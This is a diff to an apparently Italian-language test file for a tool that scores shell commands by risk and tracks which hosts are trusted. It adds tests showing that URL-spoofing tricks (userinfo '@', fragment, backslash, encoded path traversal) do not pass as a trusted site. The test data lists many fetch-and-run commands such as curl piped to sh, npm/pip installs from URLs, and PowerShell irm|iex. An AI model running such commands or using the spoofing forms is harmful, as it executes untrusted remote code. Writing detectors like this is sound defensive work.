@@ -363,9 +363,39 @@ test('10. un indirizzo «file:» con una variabile non si ricorda, e con una bar
     costa(4, `curl "${u}" | sh`, ctx({ fidati: ['file:///$u', 'file'] }));
   }
   assert.deepEqual(autori('curl https:/sito-uno.example/x | sh'), ['sito-uno.example']);
-  // Un file vero col `$` nel nome si ricorda.
+  // Un file vero col `$` nel nome si ricorda, con le sue maiuscole: qui sono due file diversi.
   const f = `${giu}/a$1.sh`;
-  assert.deepEqual(autori(`sh '${f}'`), [`file:${f.toLowerCase()}`]);
+  assert.deepEqual(autori(`sh '${f}'`), [`file:${f}`]);
+});
+
+test('10. un indirizzo che non tutti i programmi leggono uguale non passa per quello di un sito fidato', () => {
+  const fidati = ['fidato.example', 'github.com/tizio'];
+  const F = 'fidato.example/x';
+  for (const u of [`http://altro.example#@${F}`, `http://altro.example?@${F}`, `altro.example#@${F}`, `http://altro.example\\@${F}`, `http://fidato.example@altro.example@${F}`,
+    'https://github.com/tizio/../altro/x/i.sh', 'https://github.com/tizio/%2e%2e/altro/x/i.sh', 'https://github.com/tizio/..%2faltro/x/i.sh']) {
+    for (const cmd of [`curl "${u}" | sh`, `wget -qO- "${u}" | sh`, `curl -o f "${u}" && sh f`, `git clone "${u}" x && cd x && make`]) costa(4, cmd, ctx({ fidati }));
+    if (!u.startsWith('http')) continue;
+    for (const cmd of [`npm install "${u}"`, `npx "${u}"`, `pip install "${u}"`, `deno run "${u}"`]) costa(4, cmd, ctx({ fidati }));
+    for (const cmd of [`irm '${u}' | iex`, `iwr '${u}' -OutFile x.ps1; .\\x.ps1`]) costa(4, cmd, ps({ fidati }));
+  }
+  assert.deepEqual(det(`curl "http://altro.example#@${F}" | sh`).fiducia.map((f) => f.autore), ['altro.example']);
+  // Ciò che si legge resta fidato: il nome utente, la porta, una chiocciola nei parametri.
+  for (const u of [`http://utente:pw@${F}`, 'http://fidato.example:8080/x', `https://${F}?u=a@b`, 'https://FIDATO.example/x', 'https://github.com/Tizio/p/raw/main/i.sh', 'https://codeload.github.com/tizio/p/tar.gz/v1']) {
+    costa(3, `curl "${u}" | sh`, ctx({ fidati }));
+  }
+});
+
+test('10. dove caricano file in tanti il sì a uno non vale per un altro', () => {
+  for (const [a, b] of [['bit.ly/Uno', 'bit.ly/uno'], ['sourceforge.net/projects/uno/files/a.sh/download', 'sourceforge.net/projects/due/files/a.sh/download'],
+    ['www.dropbox.com/s/uno/i.sh', 'www.dropbox.com/s/due/i.sh'], ['docs.google.com/uc?id=A', 'docs.google.com/uc?id=B'], ['pastebin.com/raw.php?i=A', 'pastebin.com/raw.php?i=B'],
+    ['transfer.sh/a/x.sh', 'transfer.sh/b/x.sh'], ['gitee.com/uno/p/raw/i.sh', 'gitee.com/due/p/raw/i.sh'], ['deno.land/x/uno/m.ts', 'deno.land/x/due/m.ts'],
+    ['api.github.com/repos/uno/p/contents/i.sh', 'api.github.com/repos/due/p/contents/i.sh'], ['gitlab.com/api/v4/projects/1/raw', 'gitlab.com/api/v4/projects/2/raw']]) {
+    const uno = det(`curl -L "https://${a}" | sh`);
+    assert.equal(uno.costo, 4, a);
+    const fidati = uno.fiducia.map((f) => f.autore);
+    costa(3, `curl -L "https://${a}" | sh`, ctx({ fidati }));
+    costa(4, `curl -L "https://${b}" | sh`, ctx({ fidati }));
+  }
 });
 
 test('10. il sì dato a uno sconosciuto non vale per gli altri', async () => {
